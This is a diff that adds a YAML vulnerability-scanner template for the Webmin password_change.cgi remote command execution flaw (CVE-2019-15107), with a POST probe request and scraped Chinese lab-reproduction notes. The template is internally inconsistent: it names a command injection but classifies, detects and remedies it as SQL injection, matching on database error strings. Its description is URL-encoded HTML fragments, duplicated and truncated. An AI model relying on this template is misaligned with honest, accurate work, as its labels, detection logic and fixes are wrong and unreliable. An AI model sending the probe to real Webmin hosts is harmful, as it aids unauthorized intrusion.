@@ -1,0 +1,115 @@
+Id:
+VulnIde: 'vuln-Tss-6304'
+Name: 'Webmin 远程命令执行（CVE-2019-15107）漏洞利用'
+CVEId: 'CVE-2019-15107'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/password\_change.cgi'
+    Headers: |-
+      Accept: \*/\*
+      User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)
+      Cookie: redirect=1; testing=1; sid=x; sessiontest=1
+      Referer: https://your-ip:10000/session\_login.cgi
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      user=root&pam=&expired=2&old=ls&new1=test2&new2=test2
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Webmin 远程命令执行（CVE-2019-15107）漏洞利用
+  
+  【复现要点（语料节选）】
+  %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/ZhELKxYl-VbOCB1DO8QdZQ"%3Ehttps://mp.weixin.qq.com/s/ZhELKxYl-VbOCB1DO8QdZQ%3C/a%3E)%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686146754423.gif" alt="image"%3E%3C/p%3E
+  %3Cp%3EWebmin 是一个用于管理类 Unix 系统的管理配置工具，具有 Web 页面。在其找回密码页面中，存在一处无需权限的命令注入漏洞，通过这个漏洞攻击者即可以执行任意系统命令。%3Cbr%3E
+  使用 vulhub 搭建 docker 环境%3Cbr%3E
+  进入 / vulhub-master/webmin/CVE-2019-15107，sudo docker-compose up -d，下载并启动环境%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240630/1719686148668972.png" alt="image"%3E%3Cbr%3E
+  进入主页%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686149511277.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E访问 https://ip:10000/password_change.cgi 根据提示在 docker 容器进行修改%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686150714126.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E进入 docker 容器%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686151868917.png" alt="image"%3E%3C/p%3E
+  %3Cp%3Evi /etc/webmin/config，修改 / etc/webmin/config%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-12439）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112439
+  https://mp.weixin.qq.com/s/ZhELKxYl-VbOCB1DO8QdZQ
+  https://mp.weixin.qq.com/s/ZhELKxYl-VbOCB1DO8QdZQ%3C/a%3E
+  http://mp.weixin.qq.com/s?__biz=MzAxMjE3ODU3MQ==&mid=2650485862&idx=3&sn=befa5b706dc20ba6c6324b867c55d73b&chksm=83ba5182b4cdd894b7baf61d5cc5f21433969989f0656f353ef0d07f695a90f3e89942e1d317&scene=21#wechat_redirect
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Webmin 远程命令执行（CVE-2019-15107）漏洞利用
+    Description: |
+      【语料描述】Webmin 远程命令执行（CVE-2019-15107）漏洞利用
+      
+      【复现要点（语料节选）】
+      %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/ZhELKxYl-VbOCB1DO8QdZQ"%3Ehttps://mp.weixin.qq.com/s/ZhELKxYl-VbOCB1DO8QdZQ%3C/a%3E)%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686146754423.gif" alt="image"%3E%3C/p%3E
+      %3Cp%3EWebmin 是一个用于管理类 Unix 系统的管理配置工具，具有 Web 页面。在其找回密码页面中，存在一处无需权限的命令注入漏洞，通过这个漏洞攻击者即可以执行任意系统命令。%3Cbr%3E
+      使用 vulhub 搭建 docker 环境%3Cbr%3E
+      进入 / vulhub-master/webmin/CVE-2019-15107，sudo docker-compose up -d，下载并启动环境%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240630/1719686148668972.png" alt="image"%3E%3Cbr%3E
+      进入主页%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686149511277.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E访问 https://ip:10000/password_change.cgi 根据提示在 docker 容器进行修改%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686150714126.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E进入 docker 容器%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719686151868917.png" alt="image"%3E%3C/p%3E
+      %3Cp%3Evi /etc/webmin/config，修改 / etc/webmin/config%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-12439）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-12439)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-12439). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
